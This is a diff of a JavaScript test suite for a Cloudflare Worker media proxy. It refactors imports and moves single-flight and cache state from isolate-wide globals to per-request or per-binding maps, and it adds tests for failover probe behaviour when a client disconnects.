@@ -2,58 +2,92 @@ import assert from "node:assert/strict";
 import { readFile } from "node:fs/promises";
 import test from "node:test";
 
-import { createTestApplication } from "../worker/testing/hooks.js";
+import { minifyInlineHtmlTemplateFragment } from "../scripts/worker-build-lib.mjs";
+import { serializeBoundedJson as serializeBoundedLogDetailJson } from "../worker/core/bounded-json.js";
+import {
+  hashPlaybackSessionFingerprint,
+  hashStableStringParts,
+  hashStableText,
+  hashStableText64,
+} from "../worker/core/hashing.js";
+import { normalizeNodeNameList, runWithConcurrency } from "../worker/core/primitives.js";
+import { isForbiddenRuntimeAsset } from "../worker/runtime/admin/html-asset-policy.js";
+import { buildResolvedAdminIndexState } from "../worker/runtime/admin/index-source.js";
+import { detectCloudflareWorkerScriptUploadSyntax } from "../worker/runtime/admin/worker-upload.js";
 import {
   AdminConsoleFacade,
-  Config,
   NodeProxyFacade,
   ScheduledMaintenanceFacade,
-  buildCanonicalWorkerMetadataCacheKey,
   buildDailyTelegramSummaryMessage,
-  buildDnsIpWorkspaceSummary,
-  buildProbeUpstreamUrl,
   buildProxyAccessRuleProfile,
-  buildResolvedAdminIndexState,
-  buildUpstreamProxyUrl,
-  buildWorkerMetadataCacheIdentityPartition,
-  buildWorkerMetadataCacheLookupRequest,
-  buildWorkerMetadataCachePolicyRevision,
-  buildWorkerMetadataPrewarmIdentityPartition,
   fetchDnsIpItemsFromUrlSource,
   createProxyRequestLifecycle,
-  createTargetRecord,
   createWorkerApplication,
   convertTmdbRequestFromUrl,
   defineAnalyticsCacheMethods,
   defineDatabaseStatusMethods,
   defineNodeRepositoryMethods,
-  getDueScheduledClockSlots,
   logBindingStates,
+  getExecutionBindingCacheState,
   getNodeBindingCacheState,
   getRuntimeConfig,
-  hasWorkerMetadataPrivateIdentity,
-  hashStableStringParts,
+  getRuntimeConfigCacheState,
   invalidateNodesRevisionCache,
   invalidateRuntimeConfigCache,
-  isEmbyWebProxyPath,
   isolateState,
-  resolveEffectiveRoutingDecisionMode,
-  resolvePlaybackInfoRewriteUrlMode,
-  resolveRoutingDecisionMode,
   runKvDataMutation,
   runSingleFlight,
-  runWithConcurrency,
   resetRuntimeBindingStates,
-  sanitizeRuntimeConfig,
-  serializeBoundedLogDetailJson,
   serveMedbItemsCounts,
 } from "../worker/runtime/application-facades.js";
+import { Config } from "../worker/runtime/config/defaults.js";
+import { sanitizeRuntimeConfig } from "../worker/runtime/config/model.js";
+import {
+  resolveEffectiveRoutingDecisionMode,
+  resolveRoutingDecisionMode,
+} from "../worker/runtime/config/routing-model.js";
+import {
+  buildDnsIpWorkspaceSummary,
+  extractIpListFromText,
+  extractStructuredDnsIpCandidatesFromCarrierHtml,
+  isReservedOrPrivateIpAddress,
+} from "../worker/runtime/dns/pool-model.js";
+import { getDueScheduledClockSlots } from "../worker/runtime/maintenance/time-model.js";
+import { resolveEffectiveNodeRealClientIpMode } from "../worker/runtime/nodes/legacy-model.js";
+import { normalizeNodeRealClientIpMode } from "../worker/runtime/nodes/policy-model.js";
+import { createTargetRecord } from "../worker/runtime/nodes/target-model.js";
+import { IMAGE_MISS_CACHE_TTL_SEC } from "../worker/runtime/proxy/constants.js";
+import { buildProxyErrorState } from "../worker/runtime/proxy/http/proxy-error-response.js";
+import {
+  buildCanonicalWorkerMetadataCacheKey,
+  buildNodeDerivedCacheRevision,
+  buildWorkerMetadataCacheIdentityPartition,
+  buildWorkerMetadataCacheLookupRequest,
+  buildWorkerMetadataCachePolicyRevision,
+  buildWorkerMetadataPrewarmIdentityPartition,
+  hasWorkerMetadataPrivateIdentity,
+  PUBLIC_METADATA_IDENTITY_PARTITION,
+} from "../worker/runtime/proxy/metadata-cache/model.js";
+import { PlaybackInfoCacheStore } from "../worker/runtime/proxy/playback/cache.js";
 import {
   createPlaybackInfoRepresentation,
   inspectPlaybackInfoResponse,
 } from "../worker/runtime/proxy/playback/contract.js";
-import { PlaybackInfoCacheStore } from "../worker/runtime/proxy/playback/cache.js";
-import { hashStableText } from "../worker/core/hashing.js";
+import { sanitizePlaybackInfoSerializedResponseHeaders } from "../worker/runtime/proxy/playback/rewrite.js";
+import { isPlaybackCriticalProxyPath } from "../worker/runtime/proxy/routing/path-classification.js";
+import {
+  getCorsHeadersForResponse,
+  isEmbyWebProxyPath,
+} from "../worker/runtime/proxy/routing/path-model.js";
+import {
+  buildPlaybackRelayProxyUrl,
+  buildProbeUpstreamUrl,
+  buildUpstreamProxyUrl,
+  resolvePlaybackInfoRewriteUrlMode,
+  resolvePlaybackRelayRequest,
+  sanitizeSyntheticRedirectHeaders,
+} from "../worker/runtime/proxy/routing/url-model.js";
+import { createTestApplication } from "../worker/testing/hooks.js";
 // 与 frontend/scripts/build-admin-vendor.mjs 的 pins 一致：vendor 产物文件名 = hashStableText(upstreamUrl)。
 const BUNDLED_VENDOR_PINS = [
   "https://cdn.jsdelivr.net/npm/vue@3.5.32/dist/vue.runtime.global.prod.js",
@@ -879,6 +913,100 @@ test("failover probes skip the fallback retry when the remaining wait budget is 
   assert.deepEqual(attempts, ["Inbound/9"]);
 });
 
+test("failover probes survive the initiating client's disconnect", async () => {
+  const fakeEnv = {};
+  const failoverContext = {
+    eligible: true,
+    cacheKey: "probe-client-abort",
+    preferredTtlMs: 300000,
+    probeParallelism: 2,
+    probePath: "/emby/system/ping",
+    probePreferGet: true,
+    probeTimeoutMs: 2000,
+    waitTimeoutMs: 3000,
+  };
+  const client = new AbortController();
+  const requestLifecycle = createProxyRequestLifecycle(client.signal);
+  const execution = {
+    env: fakeEnv,
+    request: { signal: client.signal, headers: new Headers() },
+    requestLifecycle,
+    failoverContext,
+  };
+  let probeSignal = null;
+  let probeResult = null;
+  await withWorkerGlobals(
+    {
+      fetch: async (_url, init = {}) => {
+        probeSignal = init.signal || null;
+        await new Promise((resolve) => setTimeout(resolve, 10));
+        if (probeSignal?.aborted)
+          throw Object.assign(new Error("The operation was aborted"), { name: "AbortError" });
+        return new Response(null, { status: 200 });
+      },
+    },
+    async () => {
+      const pending = proxyService.runFailoverProbeTask(execution, [
+        createTargetRecord("https://origin-a.test"),
+      ]);
+      client.abort();
+      probeResult = await pending;
+    },
+  );
+  requestLifecycle.dispose();
+  // 探测是 isolate 级共享的（join 同一个 inFlightProbe）：发起者断线不能把它掐断，
+  // 否则其他正在等这次探测的请求只会收到一个假 miss。
+  assert.equal(probeResult.status, "ok");
+  assert.equal(
+    probeSignal?.aborted,
+    false,
+    "the probe fetch must not be bound to the initiator's disconnect",
+  );
+  assert.ok(
+    String(probeResult.winnerTargetKey || "").trim(),
+    "the probe must still elect a winner",
+  );
+  const entry = getExecutionBindingCacheState(fakeEnv).ProxyFailoverStateCache.get(
+    failoverContext.cacheKey,
+  );
+  assert.equal(entry?.lastProbeResult?.status, "ok");
+});
+
+test("an all-aborted failover probe is not recorded as a shared miss", async () => {
+  const fakeEnv = {};
+  const failoverContext = {
+    eligible: true,
+    cacheKey: "probe-all-aborted",
+    preferredTtlMs: 300000,
+    probeParallelism: 2,
+    probePath: "/emby/system/ping",
+    probePreferGet: true,
+    probeTimeoutMs: 2000,
+    waitTimeoutMs: 3000,
+  };
+  const execution = { env: fakeEnv, request: { headers: new Headers() }, failoverContext };
+  let probeResult = null;
+  await withWorkerGlobals(
+    {
+      fetch: async () => {
+        throw Object.assign(new Error("The operation was aborted"), { name: "AbortError" });
+      },
+    },
+    async () => {
+      probeResult = await proxyService.runFailoverProbeTask(execution, [
+        createTargetRecord("https://origin-a.test"),
+      ]);
+    },
+  );
+  assert.equal(probeResult.status, "miss");
+  assert.ok(probeResult.attempts.every((attempt) => attempt.aborted === true));
+  const entry = getExecutionBindingCacheState(fakeEnv).ProxyFailoverStateCache.get(
+    failoverContext.cacheKey,
+  );
+  // 没有任何真实失败信号时不写 miss：否则一次断开会把这个节点/路由的后台故障转移刷新冻住一个 TTL。
+  assert.equal(entry?.lastProbeResult ?? null, null);
+});
+
 test("node GET probes use the fixed public-info path with a ten second default", async () => {
   assert.equal(Config.Defaults.PingTimeoutMs, 10000);
   const requests = [];
@@ -1325,7 +1453,7 @@ test("monthly traffic stats are on-demand cached without touching D1", async () 
   };
 
   invalidateRuntimeConfigCache();
-  isolateState.DashboardMonthlyTrafficCache.clear();
+  getExecutionBindingCacheState(env).DashboardMonthlyTrafficCache.clear();
   await withWorkerGlobals({ fetch, caches: { default: edgeCache } }, async () => {
     const firstResponse = await adminActions.getMonthlyTrafficStats(
       {},
@@ -1356,7 +1484,7 @@ test("monthly traffic stats are on-demand cached without touching D1", async () 
     assert.equal((await memoryResponse.json()).cacheStatus, "cache");
     assert.equal(graphqlRequestCount, liveRequestCount);
 
-    isolateState.DashboardMonthlyTrafficCache.clear();
+    getExecutionBindingCacheState(env).DashboardMonthlyTrafficCache.clear();
     const edgeResponse = await adminActions.getMonthlyTrafficStats(
       {},
       {
@@ -1382,13 +1510,13 @@ test("monthly traffic splits GraphQL windows to one day while preserving edge re
   const ranges = [];
   const fetch = async (input, init = {}) => {
     assert.equal(String(input), "https://api.cloudflare.com/client/v4/graphql");
-    const query = String(JSON.parse(String(init.body || "{}")).query || "");
-    const startMatch = /datetime_geq:\s*"([^"]+)"/.exec(query);
-    const endMatch = /datetime_leq:\s*"([^"]+)"/.exec(query);
-    assert.ok(startMatch);
-    assert.ok(endMatch);
-    const startTs = Date.parse(startMatch[1]);
-    const endTs = Date.parse(endMatch[1]);
+    const parsedBody = JSON.parse(String(init.body || "{}"));
+    const startIso = parsedBody.variables?.startIso || "";
+    const endIso = parsedBody.variables?.endIso || "";
+    assert.ok(startIso);
+    assert.ok(endIso);
+    const startTs = Date.parse(startIso);
+    const endTs = Date.parse(endIso);
     assert.ok(endTs - startTs < dayMs);
     ranges.push({ startTs, endTs });
     return new Response(
@@ -1451,10 +1579,10 @@ test("monthly traffic falls back to the KV day archive when Cloudflare drops out
   let cfRequestCount = 0;
   const fetch = async (input, init = {}) => {
     cfRequestCount += 1;
-    const query = String(JSON.parse(String(init.body || "{}")).query || "");
-    const startMatch = /datetime_geq:\s*"([^"]+)"/.exec(query);
-    assert.ok(startMatch);
-    if (Date.parse(startMatch[1]) < cutoffTs) {
+    const parsedBody = JSON.parse(String(init.body || "{}"));
+    const startIso = parsedBody.variables?.startIso || "";
+    assert.ok(startIso);
+    if (Date.parse(startIso) < cutoffTs) {
       return new Response(JSON.stringify({ errors: [{ message: "cf_graphql_error" }] }), {
         headers: { "Content-Type": "application/json" },
       });
@@ -1495,9 +1623,9 @@ test("monthly traffic reports a partial total when no CF or archive data exists"
   const cutoffTs = nowMsValue - 7 * dayMs;
   const { kv } = createInMemoryKvStore();
   const fetch = async (input, init = {}) => {
-    const query = String(JSON.parse(String(init.body || "{}")).query || "");
-    const startMatch = /datetime_geq:\s*"([^"]+)"/.exec(query);
-    if (Date.parse(startMatch[1]) < cutoffTs) {
+    const parsedBody = JSON.parse(String(init.body || "{}"));
+    const startIso = parsedBody.variables?.startIso || "";
+    if (Date.parse(startIso) < cutoffTs) {
       return new Response(JSON.stringify({ errors: [{ message: "cf_graphql_error" }] }), {
         headers: { "Content-Type": "application/json" },
       });
@@ -1671,7 +1799,6 @@ test("stable admin shell cache-hit status writes are throttled per D1 binding", 
     assert.equal(writes.length, 1);
     assert.deepEqual(Object.keys(isolateState.AdminShellStatusWriteState.get(db) || {}).sort(), [
       "fingerprint",
-      "writePromise",
       "writtenAt",
     ]);
 
@@ -2189,8 +2316,7 @@ test("remote shell cache identity separates legacy, transform, and full bootstra
 });
 
 test("legacy stale cache migrates to the current key before one failing SWR task", async () => {
-  isolateState.SingleFlightTasks.clear();
-  isolateState.AdminRemoteShellCacheMutationChains.clear();
+  const adminEnv = { ADMIN_PATH: "/admin" };
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const legacyHtml =
     '<!doctype html><html><head><script id="admin-bootstrap" type="application/json">{"old":true}</script><script>tailwind.config={}</script></head><body><div id="app"></div></body></html>';
@@ -2247,7 +2373,7 @@ test("legacy stale cache migrates to the current key before one failing SWR task
     async () => {
       const response = await renderRemoteAdminPage(
         new Request("https://worker.test/admin"),
-        { ADMIN_PATH: "/admin" },
+        adminEnv,
         ctx,
         { ok: true, missing: [] },
         remoteShellIndexUrl,
@@ -2278,13 +2404,10 @@ test("legacy stale cache migrates to the current key before one failing SWR task
   assert.match(storedWrites[0].html, /id="admin-tailwind-prelude"/);
   assert.equal(storedResponses.has(storedWrites[0].url.href), true);
   assert.equal(reportedWarnings.length, 1);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
-  assert.equal(isolateState.AdminRemoteShellCacheMutationChains.size, 0);
 });
 
-test("concurrent legacy migration cannot overwrite a fresh revalidation in one isolate", async () => {
-  isolateState.SingleFlightTasks.clear();
-  isolateState.AdminRemoteShellCacheMutationChains.clear();
+test("concurrent legacy migrations run independently without cross-request promise chains", async () => {
+  const adminEnv = { ADMIN_PATH: "/admin" };
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const legacyHtml = adminShellDocument({
     head: "<script>tailwind.config={}</script>",
@@ -2298,7 +2421,6 @@ test("concurrent legacy migration cannot overwrite a fresh revalidation in one i
     sourceUrl: remoteShellIndexUrl,
     cachedAt: 1,
   });
-  const freshCommitted = createDeferred();
   const backgroundTasks = [];
   let currentMatchCount = 0;
   let legacyMatchCount = 0;
@@ -2318,16 +2440,10 @@ test("concurrent legacy migration cannot overwrite a fresh revalidation in one i
     },
     async put(_request, response) {
       const html = await response.clone().text();
-      if (html.includes("legacy-marker")) {
-        staleWriteCount += 1;
-        if (staleWriteCount > 1) await freshCommitted.promise;
-      } else if (html.includes("fresh-marker")) {
-        freshWriteCount += 1;
-      } else {
-        throw new Error("unexpected remote shell cache write");
-      }
+      if (html.includes("legacy-marker")) staleWriteCount += 1;
+      else if (html.includes("fresh-marker")) freshWriteCount += 1;
+      else throw new Error("unexpected remote shell cache write");
       currentStoredResponse = response.clone();
-      if (html.includes("fresh-marker")) freshCommitted.resolve();
     },
   };
   const ctx = {
@@ -2341,7 +2457,6 @@ test("concurrent legacy migration cannot overwrite a fresh revalidation in one i
       caches: { default: edgeCache },
       fetch: async () => {
         revalidationFetchCount += 1;
-        if (revalidationFetchCount > 1) throw new Error("duplicate revalidation");
         return new Response(adminShellDocument({ body: '<div id="app">fresh-marker</div>' }), {
           headers: {
             "Content-Type": "text/html; charset=utf-8",
@@ -2355,7 +2470,7 @@ test("concurrent legacy migration cannot overwrite a fresh revalidation in one i
       const render = () =>
         renderRemoteAdminPage(
           new Request("https://worker.test/admin"),
-          { ADMIN_PATH: "/admin" },
+          adminEnv,
           ctx,
           { ok: true, missing: [] },
           remoteShellIndexUrl,
@@ -2369,19 +2484,16 @@ test("concurrent legacy migration cannot overwrite a fresh revalidation in one i
     },
   );
 
-  assert.equal(currentMatchCount, 2);
-  assert.equal(legacyMatchCount, 1);
-  assert.equal(staleWriteCount, 1);
-  assert.equal(freshWriteCount, 1);
-  assert.equal(revalidationFetchCount, 1);
+  assert.equal(currentMatchCount, 4);
+  assert.equal(legacyMatchCount, 2);
+  assert.equal(staleWriteCount, 2);
+  assert.equal(freshWriteCount, 2);
+  assert.equal(revalidationFetchCount, 2);
   assert.match(await currentStoredResponse.text(), /fresh-marker/);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
-  assert.equal(isolateState.AdminRemoteShellCacheMutationChains.size, 0);
 });
 
-test("legacy migration waits for an in-flight fresh write after current-cache eviction", async () => {
-  isolateState.SingleFlightTasks.clear();
-  isolateState.AdminRemoteShellCacheMutationChains.clear();
+test("legacy migration proceeds independently after current-cache eviction", async () => {
+  const adminEnv = { ADMIN_PATH: "/admin" };
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const staleResponse = buildAdminRemoteShellStoredResponse(
     adminShellDocument({ body: '<div id="app">stale-marker</div>' }),
@@ -2402,7 +2514,6 @@ test("legacy migration waits for an in-flight fresh write after current-cache ev
   const revalidationFetchStarted = createDeferred();
   const allowFreshFetch = createDeferred();
   const legacyMatchObserved = createDeferred();
-  const freshCommitted = createDeferred();
   const backgroundTasks = [];
   let currentStoredResponse = staleResponse.clone();
   let revalidationFetchCount = 0;
@@ -2423,12 +2534,10 @@ test("legacy migration waits for an in-flight fresh write after current-cache ev
       if (html.includes("fresh-marker")) {
         freshWriteCount += 1;
         currentStoredResponse = response.clone();
-        freshCommitted.resolve();
         return;
       }
       if (html.includes("legacy-marker")) {
         staleWriteCount += 1;
-        await freshCommitted.promise;
         currentStoredResponse = response.clone();
         return;
       }
@@ -2443,7 +2552,7 @@ test("legacy migration waits for an in-flight fresh write after current-cache ev
   const render = () =>
     renderRemoteAdminPage(
       new Request("https://worker.test/admin"),
-      { ADMIN_PATH: "/admin" },
+      adminEnv,
       ctx,
       { ok: true, missing: [] },
       remoteShellIndexUrl,
@@ -2468,23 +2577,19 @@ test("legacy migration waits for an in-flight fresh write after current-cache ev
       await revalidationFetchStarted.promise;
 
       currentStoredResponse = null;
-      const secondResponsePromise = render();
+      const secondResponse = await render();
       await legacyMatchObserved.promise;
+      assert.match(await secondResponse.text(), /legacy-marker/);
       allowFreshFetch.resolve();
-
-      const secondResponse = await secondResponsePromise;
-      assert.match(await secondResponse.text(), /fresh-marker/);
       await Promise.all(backgroundTasks);
     },
   );
 
-  assert.equal(revalidationFetchCount, 1);
+  assert.equal(revalidationFetchCount, 2);
   assert.equal(legacyMatchCount, 1);
-  assert.equal(staleWriteCount, 0);
-  assert.equal(freshWriteCount, 1);
+  assert.equal(staleWriteCount, 1);
+  assert.equal(freshWriteCount, 2);
   assert.match(await currentStoredResponse.text(), /fresh-marker/);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
-  assert.equal(isolateState.AdminRemoteShellCacheMutationChains.size, 0);
 });
 
 test("304 refresh preserves representation and upstream validators", async () => {
@@ -2549,7 +2654,7 @@ test("304 refresh preserves representation and upstream validators", async () =>
 });
 
 test("cached remote shell route returns a stable conditional 304", async () => {
-  isolateState.SingleFlightTasks.clear();
+  const adminEnv = { ADMIN_PATH: "/admin" };
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const cachedResponse = buildAdminRemoteShellStoredResponse(
     adminShellDocument({ body: '<div id="app">cached</div>' }),
@@ -2585,7 +2690,7 @@ test("cached remote shell route returns a stable conditional 304", async () => {
         new Request("https://worker.test/admin", {
           headers: { "If-None-Match": '"route-representation-etag"' },
         }),
-        { ADMIN_PATH: "/admin" },
+        adminEnv,
         null,
         { ok: true, missing: [] },
         remoteShellIndexUrl,
@@ -2601,11 +2706,9 @@ test("cached remote shell route returns a stable conditional 304", async () => {
 
   assert.equal(cacheReadCount, 1);
   assert.equal(fetchCount, 0);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
 });
 
 test("remote shell does not reuse source Last-Modified for transformed representations", async () => {
-  isolateState.SingleFlightTasks.clear();
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const cachedResponse = buildAdminRemoteShellStoredResponse(
     adminShellDocument({ body: '<div id="app">new-bootstrap</div>' }),
@@ -2647,8 +2750,8 @@ test("remote shell does not reuse source Last-Modified for transformed represent
   );
 });
 
-test("concurrent remote shell cold loads share one upstream fetch", async () => {
-  isolateState.SingleFlightTasks.clear();
+test("concurrent remote shell cold loads do not share cross-request promises", async () => {
+  const adminEnv = { ADMIN_PATH: "/admin" };
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const fetchGate = createDeferred();
   let upstreamFetchCount = 0;
@@ -2681,7 +2784,7 @@ test("concurrent remote shell cold loads share one upstream fetch", async () => 
         const requests = Array.from({ length: 6 }, () =>
           renderRemoteAdminPage(
             new Request("https://worker.test/admin"),
-            { ADMIN_PATH: "/admin" },
+            adminEnv,
             null,
             { ok: true, missing: [] },
             remoteShellIndexUrl,
@@ -2701,14 +2804,12 @@ test("concurrent remote shell cold loads share one upstream fetch", async () => 
     kernel.patchOpsStatus = originalPatchOpsStatus;
   }
 
-  assert.equal(upstreamFetchCount, 1);
-  assert.equal(cacheWriteCount, 1);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
+  assert.equal(upstreamFetchCount, 6);
+  assert.equal(cacheWriteCount, 6);
 });
 
 test("cached remote shell responses are materialized before leaving their loader", async () => {
-  isolateState.SingleFlightTasks.clear();
-  isolateState.AdminRemoteShellCacheMutationChains.clear();
+  const adminEnv = { ADMIN_PATH: "/admin" };
   const remoteShellIndexUrl = "https://example.test/releases/v1/index.html";
   const matchedResponse = buildAdminRemoteShellStoredResponse(
     adminShellDocument({ body: '<div id="app">cached-shell</div>' }),
@@ -2741,7 +2842,7 @@ test("cached remote shell responses are materialized before leaving their loader
       async () => {
         const response = await renderRemoteAdminPage(
           new Request("https://worker.test/admin"),
-          { ADMIN_PATH: "/admin" },
+          adminEnv,
           { waitUntil() {} },
           { ok: true, missing: [] },
           remoteShellIndexUrl,
@@ -2755,8 +2856,6 @@ test("cached remote shell responses are materialized before leaving their loader
     kernel.patchOpsStatus = originalPatchOpsStatus;
   }
   assert.equal(cacheWriteCount, 0);
-  assert.equal(isolateState.SingleFlightTasks.size, 0);
-  assert.equal(isolateState.AdminRemoteShellCacheMutationChains.size, 0);
 });
 
 test("vendor warmup preserves order and limits concurrency", async () => {
@@ -2822,7 +2921,9 @@ test("metadata cache keys partition identities without exposing credentials", as
     buildWorkerMetadataCacheIdentityPartition(secondIdentityRequest),
   ]);
 
-  assert.match(anonymousPartition, /^[a-f0-9]{64}$/);
+  assert.equal(anonymousPartition, PUBLIC_METADATA_IDENTITY_PARTITION);
+  assert.match(firstPartition, /^[a-f0-9]{16}$/);
+  assert.match(secondPartition, /^[a-f0-9]{16}$/);
   assert.notEqual(firstPartition, secondPartition);
   assert.equal(hasWorkerMetadataPrivateIdentity(anonymousRequest), false);
   assert.equal(hasWorkerMetadataPrivateIdentity(firstIdentityRequest), true);
@@ -2891,14 +2992,13 @@ test("metadata prewarm partitions each target's sensitive query", async () => {
     ),
   ]);
 
-  assert.match(firstPartition, /^[a-f0-9]{64}$/);
+  assert.match(firstPartition, /^[a-f0-9]{16}$/);
   assert.notEqual(firstPartition, secondPartition);
   assert.doesNotMatch(firstPartition, /target-secret|shared-header-secret|shared-session/);
 });
 
 test("metadata prewarm single-flight has four slots and always releases failed entries", async () => {
-  const tasks = isolateState.MetadataPrewarmTasks;
-  tasks.clear();
+  const tasks = new Map();
   const gate = createDeferred();
   let started = 0;
   const flights = Array.from({ length: 4 }, (_, index) =>
@@ -2909,6 +3009,7 @@ test("metadata prewarm single-flight has four slots and always releases failed e
         await gate.promise;
         return { cached: true, bytes: 1 };
       },
+      tasks,
     ),
   );
   await Promise.resolve();
@@ -2918,11 +3019,13 @@ test("metadata prewarm single-flight has four slots and always releases failed e
   const rejectedForCapacity = await proxyService.runMetadataPrewarmSingleFlight(
     new Request("https://cache.test/asset-5"),
     async () => ({ cached: true, bytes: 1 }),
+    tasks,
   );
   assert.equal(rejectedForCapacity.skipped, true);
   const joined = proxyService.runMetadataPrewarmSingleFlight(
     new Request("https://cache.test/asset-0"),
     async () => assert.fail("same final cache key must join the active task"),
+    tasks,
   );
 
   gate.resolve();
@@ -2937,10 +3040,12 @@ test("metadata prewarm single-flight has four slots and always releases failed e
       async () => {
         throw new Error("prewarm failed");
       },
+      tasks,
     ),
     /prewarm failed/,
   );
   assert.equal(tasks.size, 0);
+  assert.equal("MetadataPrewarmTasks" in isolateState, false);
 });
 
 test("metadata prewarm byte guards cancel declared and streaming overages", async () => {
@@ -3103,6 +3208,7 @@ test("private metadata responses stay browser-private and upstream fetch bypasse
   const fetchOptions = await buildFetchOptions(
     new URL("https://origin.test/Items/1/Images/Primary"),
   );
+  assert.equal(fetchOptions.headers.get("Accept-Encoding"), "identity");
   assert.equal(fetchOptions.cache, "no-store");
   assert.equal(Object.hasOwn(fetchOptions, "cf"), false);
 });
@@ -3126,70 +3232,110 @@ test("only image 404/410 responses receive a short client cache lifetime", () =>
       )
       .get("Cache-Control");
 
-  assert.equal(headersFor(404), "public, max-age=60");
-  assert.equal(headersFor(410), "public, max-age=60");
+  assert.equal(headersFor(404), `public, max-age=${IMAGE_MISS_CACHE_TTL_SEC}`);
+  assert.equal(headersFor(410), `public, max-age=${IMAGE_MISS_CACHE_TTL_SEC}`);
   assert.equal(headersFor(403), "no-store");
   assert.equal(headersFor(500), "no-store");
   assert.equal(headersFor(404, otherTraits), "no-store");
   assert.equal(
     headersFor(404, imageTraits, "https://worker.test/image?api_key=secret"),
-    "private, max-age=60",
+    `private, max-age=${IMAGE_MISS_CACHE_TTL_SEC}`,
   );
 });
 
-test("single-flight deduplicates equal keys while distinct keys run independently", async () => {
-  isolateState.SingleFlightTasks.clear();
+test("single-flight deduplicates equal keys only within a caller-supplied request map", async () => {
+  const tasks = new Map();
   const sharedGate = createDeferred();
   let sharedLoadCount = 0;
-  const first = runSingleFlight("test:shared", async () => {
-    sharedLoadCount += 1;
-    return sharedGate.promise;
-  });
-  const second = runSingleFlight("test:shared", async () => {
-    sharedLoadCount += 1;
-    return "unexpected";
-  });
+  const first = runSingleFlight(
+    "test:shared",
+    async () => {
+      sharedLoadCount += 1;
+      return sharedGate.promise;
+    },
+    tasks,
+  );
+  const second = runSingleFlight(
+    "test:shared",
+    async () => {
+      sharedLoadCount += 1;
+      return "unexpected";
+    },
+    tasks,
+  );
   await Promise.resolve();
   assert.equal(sharedLoadCount, 1);
   sharedGate.resolve("shared-result");
   assert.deepEqual(await Promise.all([first, second]), ["shared-result", "shared-result"]);
 
+  let unscopedCount = 0;
+  const unscopedGate = createDeferred();
+  const unscopedFirst = runSingleFlight("test:unscoped", async () => {
+    unscopedCount += 1;
+    return unscopedGate.promise;
+  });
+  const unscopedSecond = runSingleFlight("test:unscoped", async () => {
+    unscopedCount += 1;
+    return "independent";
+  });
+  await Promise.resolve();
+  assert.equal(unscopedCount, 2);
+  unscopedGate.resolve("first");
+  assert.deepEqual(await Promise.all([unscopedFirst, unscopedSecond]), ["first", "independent"]);
+  assert.equal("SingleFlightTasks" in isolateState, false);
+
   const runningKeys = [];
   const [left, right] = await Promise.all([
-    runSingleFlight("test:left", async () => {
-      runningKeys.push("left");
-      await Promise.resolve();
-      return "left";
-    }),
-    runSingleFlight("test:right", async () => {
-      runningKeys.push("right");
-      await Promise.resolve();
-      return "right";
-    }),
+    runSingleFlight(
+      "test:left",
+      async () => {
+        runningKeys.push("left");
+        await Promise.resolve();
+        return "left";
+      },
+      tasks,
+    ),
+    runSingleFlight(
+      "test:right",
+      async () => {
+        runningKeys.push("right");
+        await Promise.resolve();
+        return "right";
+      },
+      tasks,
+    ),
   ]);
   assert.deepEqual(new Set(runningKeys), new Set(["left", "right"]));
   assert.deepEqual([left, right], ["left", "right"]);
 });
 
 test("single-flight rejection clears the key for a later retry", async () => {
-  isolateState.SingleFlightTasks.clear();
+  const tasks = new Map();
   let loadCount = 0;
   await assert.rejects(
-    runSingleFlight("test:retry", async () => {
-      loadCount += 1;
-      throw new Error("first attempt failed");
-    }),
+    runSingleFlight(
+      "test:retry",
+      async () => {
+        loadCount += 1;
+        throw new Error("first attempt failed");
+      },
+      tasks,
+    ),
     /first attempt failed/,
   );
-  assert.equal(isolateState.SingleFlightTasks.has("test:retry"), false);
+  assert.equal(tasks.has("test:retry"), false);
 
-  const retriedValue = await runSingleFlight("test:retry", async () => {
-    loadCount += 1;
-    return "recovered";
-  });
+  const retriedValue = await runSingleFlight(
+    "test:retry",
+    async () => {
+      loadCount += 1;
+      return "recovered";
+    },
+    tasks,
+  );
   assert.equal(retriedValue, "recovered");
   assert.equal(loadCount, 2);
-  assert.equal(isolateState.SingleFlightTasks.has("test:retry"), false);
+  assert.equal(tasks.has("test:retry"), false);
 });
 
 test("media auth normalization targets the documented Emby and Jellyfin schemes", () => {
@@ -3594,7 +3740,9 @@ test("node TMDB aggregation rewrites proxied requests only when the node switch 
 });
 
 test("TMDB lookup honours its own timeout instead of stalling the request", async () => {
-  isolateState.TmdbLookupCache.clear();
+  const tmdbEnv = { TMDB_API_READ_TOKEN: "read-token" };
+  const tmdbEnvState = getExecutionBindingCacheState(tmdbEnv);
+  tmdbEnvState.TmdbLookupCache.clear();
   const timers = [];
   await withWorkerGlobals(
     {
@@ -3612,14 +3760,14 @@ test("TMDB lookup honours its own timeout instead of stalling the request", asyn
       const source = new URL(
         "https://worker.test/Items?AnyProviderIdEquals=tmdb.321&IncludeItemTypes=Movie",
       );
-      const pending = convertTmdbRequestFromUrl(source, { TMDB_API_READ_TOKEN: "read-token" });
+      const pending = convertTmdbRequestFromUrl(source, tmdbEnv);
       for (let i = 0; i < 20 && timers.length === 0; i += 1) await Promise.resolve();
       assert.equal(timers.length, 1, "查询必须在自己的定时器里超时");
       timers[0]();
       assert.equal(await pending, null);
     },
   );
-  const failedEntry = [...isolateState.TmdbLookupCache.values()][0];
+  const failedEntry = [...tmdbEnvState.TmdbLookupCache.values()][0];
   assert.equal(failedEntry?.failed, true, "超时也要写短期负缓存");
 });
 
@@ -3656,10 +3804,12 @@ test("TMDB failures are short-cached and retried after the negative TTL", async 
 });
 
 test("TMDB lookup cache stays bounded", async () => {
-  isolateState.TmdbLookupCache.clear();
+  const tmdbEnv = { TMDB_API_READ_TOKEN: "read-token" };
+  const tmdbEnvState = getExecutionBindingCacheState(tmdbEnv);
+  tmdbEnvState.TmdbLookupCache.clear();
   const expiresAt = Date.now() + 60_000;
   for (let index = 0; index < 4100; index += 1) {
-    isolateState.TmdbLookupCache.set(`seed:${index}`, { title: "seed", year: "", expiresAt });
+    tmdbEnvState.TmdbLookupCache.set(`seed:${index}`, { title: "seed", year: "", expiresAt });
   }
   await withWorkerGlobals(
     {
